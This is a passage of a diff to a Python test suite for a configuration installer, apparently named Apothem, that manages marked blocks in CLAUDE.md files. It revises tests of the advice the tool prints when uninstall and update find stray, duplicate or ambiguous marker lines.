+    # The install record still lists CLAUDE.md, so the update that follows
+    # cannot tell your quoted pair from a block of Apothem's inside
     # your code block: it changes nothing there (never writing over your
     # example) and names the file and the code block's line. The next
     # uninstall leaves the file as it is and stays unfinished, saying to
@@ -2921,9 +2551,9 @@ def test_an_update_leaves_a_recorded_file_that_only_quotes_the_markers_as_it_is(
     profile = str(profile_minimal_path())
     code, envelope = _run("install", "--harness", "claude-code", "--profile", profile)
     assert code == 0, envelope
-    _strip_digests(claude)
-    agent = sorted((claude / "agents").glob("*.md"))[0]
-    agent.write_bytes(b"my own agent\n")
+    rules, dotfiles = claude / "rules", tmp_path / "dotfiles"
+    shutil.move(str(rules), str(dotfiles))
+    _link_folder(rules, dotfiles)
     anchor = claude / "CLAUDE.md"
     quoted = (
         f"# My notes\n\n```\n{APOTHEM_BLOCK_BEGIN}\napothem v2\n"
@@ -2932,6 +2562,7 @@ def test_an_update_leaves_a_recorded_file_that_only_quotes_the_markers_as_it_is(
     anchor.write_bytes(quoted + anchor.read_bytes())
 
     first, _ = _uninstall()
+    _restore_link(rules, dotfiles)
     before_update = anchor.read_bytes()
     code, envelope = _run("update", "--harness", "claude-code", "--profile", profile)
     after_update = anchor.read_bytes()
@@ -2965,47 +2596,37 @@ def test_an_update_leaves_a_recorded_file_that_only_quotes_the_markers_as_it_is(
     assert _unfinished(claude) is None
 
 
-def test_the_update_step_says_to_remove_another_block_first_not_that_it_is_kept(
-    claude: Path,
-) -> None:
-    # An update does not fix a file with two different blocks (here it leaves
-    # two whole blocks, one of them the pair you quote, as they are), so the
-    # advice is to fix that file first, as its warning says: follow one of its
-    # numbered fixes, which change marker lines in place. The advice covers
-    # more than the marker lines you added, and does not say "keep one block",
-    # which could lead to deleting Apothem's block and keeping your pair.
-    # It does not say an update leaves such a file as it is: in a file whose
-    # second block shows only once Apothem's is out, an update rewrites
-    # Apothem's block. The BEGIN-marker advice (an update keeps it) is not
-    # given for this file.
-    _earlier_release_with_an_edited_agent(claude)
-    anchor = claude / "CLAUDE.md"
-    quoted = (
-        f"# Notes\n\nThe markers look like:\n\n{APOTHEM_BLOCK_BEGIN}\n"
-        f"MY QUOTED EXAMPLE\n{APOTHEM_BLOCK_END}\n\n"
+def test_the_update_step_names_what_to_fix_first_for_each_kind_of_marker() -> None:
+    # An update keeps a BEGIN marker with no END, and leaves a file with two
+    # different blocks, or with a pair Apothem cannot place, as it is. Each kind
+    # gets its own advice, and a file counts in one of them only.
+    def named(name: str, **detail: str) -> MaterializationResult:
+        detail[blocks.MARKER_LEFT] = "1"
+        return _result("warning", "surgical_uninstall", Path(name), name, detail=detail)
+
+    run = MaterializationRun(
+        harness="claude_code",
+        dry_run=False,
+        results=(
+            named("stray.md"),
+            named("two.md", kept_reason=blocks.ANOTHER_BLOCK),
+            named("unclear.md", kept_reason=blocks.UNCLEAR_BLOCK),
+        ),
     )
-    anchor.write_bytes(quoted.encode() + anchor.read_bytes())
-    before = anchor.read_bytes()
 
-    code, envelope = _uninstall()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    assert anchor.read_bytes() == before
-    failure = str(envelope["results"][0]["message"])
-    another = (
+    assert _cmd_uninstall._marker_fix(run) == (
+        "fix the 1 file(s) whose warnings name a BEGIN marker with no END after "
+        "it: an update keeps that marker and the text below it as they are, and "
+        "apothem verify fails until you follow the numbered step in each warning, "
+        "which changes that marker line so it no longer reads as a marker, and "
         "fix the 1 file(s) that hold two different blocks as each warning says "
         "(follow one of its numbered fixes, which change marker lines in place): "
         "an update does not fix such a file, and apothem verify fails until you "
-        "fix it"
+        "fix it, and "
+        "fix the marker lines the warnings name in the 1 file(s) where Apothem "
+        "cannot tell its block from your text: an update leaves those files as "
+        "they are, and apothem verify fails until you fix them"
     )
-    assert f"first copy any listed file you edited or added, and {another}" in failure
-    assert "an update keeps that marker" not in failure
-    (kept,) = [
-        w
-        for w in envelope["warnings"]
-        if w.get("detail", {}).get("kept_reason") == "no-digests"
-    ]
-    assert f"Before you run apothem update, {another}" in str(kept["message"])
 
 
 # A marker pair no rule can place
@@ -3013,31 +2634,6 @@ def test_the_update_step_says_to_remove_another_block_first_not_that_it_is_kept(
 _SPLIT = (
     f"{APOTHEM_BLOCK_BEGIN}\nop text A\n```\n{APOTHEM_BLOCK_END}\n```\nop text B\n\n"
 )
-
-
-def test_the_update_step_says_to_fix_a_file_apothem_cannot_place_first(
-    claude: Path,
-) -> None:
-    # The partial uninstall's update step names the unclear file's
-    # fix, which is neither the BEGIN-marker nor the two-blocks advice.
-    _earlier_release_with_an_edited_agent(claude)
-    anchor = claude / "CLAUDE.md"
-    text = anchor.read_bytes().decode("utf-8")
-    anchor.write_bytes(
-        f"My notes:\n\n```\nmake test\n\n{text}\nMore:\n\n```sh\nls\n```\n".encode()
-    )
-
-    code, envelope = _uninstall()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    failure = str(envelope["results"][0]["message"])
-    assert (
-        "fix the marker lines the warnings name in the 1 file(s) where Apothem "
-        "cannot tell its block from your text: an update leaves those files as "
-        "they are, and apothem verify fails until you fix them"
-    ) in failure
-    (note,) = [w for w in envelope["warnings"] if w["path"] == str(anchor)]
-    assert note["detail"] == {"kept_reason": "unclear-block", "marker_left": "1"}
 
 
 def test_with_no_install_record_a_split_marker_pair_is_named_as_such(
